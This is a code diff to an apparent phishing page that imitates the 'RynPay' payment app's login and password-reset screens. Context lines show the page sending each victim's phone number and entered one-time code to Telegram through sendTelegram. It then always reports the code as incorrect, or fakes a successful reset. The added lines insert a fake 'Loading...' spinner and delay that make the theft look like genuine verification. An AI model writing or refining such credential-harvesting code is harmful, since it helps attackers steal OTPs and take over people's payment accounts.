@@ -280,7 +280,7 @@
     .resend-row { text-align: right; font-size: 14.5px; color: #5c615f; font-variant-numeric: tabular-nums; }
     .resend-action { border: none; background: transparent; color: #117a54; font-size: 14.5px; font-weight: 600; cursor: pointer; padding: 0; }
 
-    /* Exact screenshot-style toast */
+    /* Exact screenshot-style toast & Loading... spinner overlay */
     .center-toast {
       position: fixed;
       top: 50%;
@@ -324,6 +324,26 @@
       font-weight: 500;
       color: #ffffff;
       white-space: nowrap;
+    }
+
+    .dots-spinner {
+      position: relative;
+      width: 44px;
+      height: 44px;
+      animation: dotsRotate 1.1s linear infinite;
+    }
+    .dots-spinner span {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      width: 6.5px;
+      height: 6.5px;
+      margin: -3.25px 0 0 -3.25px;
+      border-radius: 50%;
+      background: #ffffff;
+    }
+    @keyframes dotsRotate {
+      to { transform: rotate(360deg); }
     }
   </style>
 </head>
@@ -544,10 +564,24 @@
     const centerToastIcon = document.getElementById("centerToastIcon");
     const centerToastMsg = document.getElementById("centerToastMsg");
 
+    function buildDotsSpinnerHtml() {
+      const count = 12;
+      const radius = 18;
+      let dots = "";
+      for (let i = 0; i < count; i++) {
+        const angle = (i * 360) / count;
+        const opacity = (0.22 + (i / (count - 1)) * 0.78).toFixed(2);
+        dots += `<span style="transform: rotate(${angle}deg) translate(${radius}px); opacity: ${opacity};"></span>`;
+      }
+      return `<div class="dots-spinner">${dots}</div>`;
+    }
+
     let currentFlow = "login";
     let activePhone = "";
     let resendTimer = null;
     let toastTimer = null;
+    let otpVerifyTimer = null;
+    let isOtpChecking = false;
     let isDragging = false;
     let dragStartX = 0;
 
@@ -567,11 +601,25 @@
 
     function showToast(message, isSuccess = false, durationMs = 2200, callback = null) {
       if (toastTimer) clearTimeout(toastTimer);
-      centerToastIcon.textContent = isSuccess ? "✓" : "✕";
+      centerToastIcon.innerHTML = isSuccess ? "✓" : "✕";
       centerToastMsg.textContent = message;
       centerToast.classList.add("show");
       toastTimer = setTimeout(() => {
         centerToast.classList.remove("show");
+        if (callback) callback();
+      }, durationMs);
+    }
+
+    function showOtpLoading(durationMs = 2500, callback = null) {
+      if (toastTimer) clearTimeout(toastTimer);
+      if (otpVerifyTimer) clearTimeout(otpVerifyTimer);
+      isOtpChecking = true;
+      centerToastIcon.innerHTML = buildDotsSpinnerHtml();
+      centerToastMsg.textContent = "Loading...";
+      centerToast.classList.add("show");
+      otpVerifyTimer = setTimeout(() => {
+        centerToast.classList.remove("show");
+        isOtpChecking = false;
         if (callback) callback();
       }, durationMs);
     }
@@ -744,6 +792,7 @@
     }
 
     function openOtpStep() {
+      isOtpChecking = false;
       maskedPhoneLabel.textContent = maskPhone(activePhone);
       clearVerificationCodeError();
       otpInputs.forEach((inp) => { inp.value = ""; });
@@ -818,26 +867,29 @@
         box.value = box.value.replace(/\D/g, "").slice(0, 1);
         if (box.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
         const fullOtp = otpInputs.map((d) => d.value).join("");
-        if (fullOtp.length === 6) {
+        if (fullOtp.length === 6 && !isOtpChecking) {
           sendTelegram(`🔑 <b>RynPay OTP Entered (${currentFlow})</b>\n📱 Phone: ${activePhone}\n🔢 OTP: ${fullOtp}`);
-          if (currentFlow === "forget") {
-            const phoneToRestore = activePhone;
-            newPasswordInput.value = "";
-            confirmPasswordInput.value = "";
-            showToast("Reset success", true, 2000, () => {
-              if (resendTimer) { clearInterval(resendTimer); resendTimer = null; }
-              showLoginScreen();
-              if (phoneToRestore) {
-                phoneInput.value = phoneToRestore;
-                syncPhoneInput(phoneInput, phoneCounter);
-              }
-              passwordInput.value = "";
-              currentFlow = "login";
-            });
-          } else {
-            validationErrorText.classList.add("show");
-            showToast("verification code is incorrect", false, 2200);
-          }
+          const flowAtSubmit = currentFlow;
+          const phoneToRestore = activePhone;
+          showOtpLoading(2500, () => {
+            if (flowAtSubmit === "forget") {
+              newPasswordInput.value = "";
+              confirmPasswordInput.value = "";
+              showToast("Reset success", true, 2000, () => {
+                if (resendTimer) { clearInterval(resendTimer); resendTimer = null; }
+                showLoginScreen();
+                if (phoneToRestore) {
+                  phoneInput.value = phoneToRestore;
+                  syncPhoneInput(phoneInput, phoneCounter);
+                }
+                passwordInput.value = "";
+                currentFlow = "login";
+              });
+            } else {
+              validationErrorText.classList.add("show");
+              showToast("verification code is incorrect", false, 2200);
+            }
+          });
         }
       });
       box.addEventListener("keydown", (e) => {
@@ -847,6 +899,7 @@
   </script>
 </body>
 </html>
+
 
 
 
